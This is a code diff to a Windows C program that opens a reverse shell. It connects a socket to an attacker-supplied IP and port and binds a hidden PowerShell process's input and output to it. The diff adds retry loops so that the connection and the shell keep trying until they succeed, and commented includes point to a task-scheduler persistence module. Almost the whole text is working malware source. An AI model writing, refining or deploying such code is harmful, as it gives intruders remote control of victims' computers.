@@ -1,8 +1,12 @@
 #define COBJMACROS
 #include <winsock2.h>
+#define COBJMACROS
+#include <winsock2.h>
 #include <stdio.h>
 #include <winreg.h>
 
+// #include "reverse_shell.c"
+// #include "task_scheduler.c"
 WSADATA wsaData;
 SOCKET Winsock;
 struct sockaddr_in hax; 
@@ -25,7 +29,11 @@ int startReverseShell(){
     hax.sin_port = htons(atoi(port));
     hax.sin_addr.s_addr = inet_addr(ip_addr);
 
-    WSAConnect(Winsock, (SOCKADDR*)&hax, sizeof(hax), NULL, NULL, NULL, NULL);
+    int connectSucceed = SOCKET_ERROR;
+    while(connectSucceed == SOCKET_ERROR){
+        Sleep(1000);
+        connectSucceed = WSAConnect(Winsock, (SOCKADDR*)&hax, sizeof(hax), NULL, NULL, NULL, NULL);
+    }
 
     memset(&si, 0, sizeof(si));
     si.cb = sizeof(si);
@@ -33,7 +41,12 @@ int startReverseShell(){
     si.hStdInput = si.hStdOutput = si.hStdError = (HANDLE)Winsock;
 
     TCHAR ps[255] = TEXT("powershell.exe");
-    CreateProcessA(NULL, ps, NULL, NULL, TRUE, CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+    
+    WINBOOL processStarted = 0;
+    while(processStarted == 0){
+        Sleep(1000);
+        processStarted = CreateProcessA(NULL, ps, NULL, NULL, TRUE, CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+    }
 
     return EXIT_SUCCESS;
 }
